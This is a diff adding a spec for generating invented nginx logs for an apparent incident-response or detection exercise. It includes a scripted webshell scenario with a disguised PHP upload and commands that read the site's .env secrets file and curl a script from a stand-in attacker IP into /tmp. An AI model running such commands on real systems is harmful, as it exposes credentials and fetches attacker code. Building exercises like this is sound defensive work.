@@ -1,0 +1,8 @@
+# Generator spec: nginx access/error logs, NBO portal behind LB 10.40.0.5 logging X-Forwarded-For. 2027-05-03..09. Invented.
+seed: 20270503
+lines: 150000
+classes: {scanning: 38900, sqli: 1020, traversal: 210, cmdi: 95, credential: 3400}
+webshell:
+  ip: 198.51.100.140
+  upload: {time: "2027-05-07T22:41:09Z", path: "/documents/upload", file: "invoice-scan.php.jpg -> stored as invoice-scan.php"}
+  commands: ["id", "uname -a", "ls /var/www", "cat /var/www/.env", "curl -s http://198.51.100.140/k.sh -o /tmp/k.sh"]
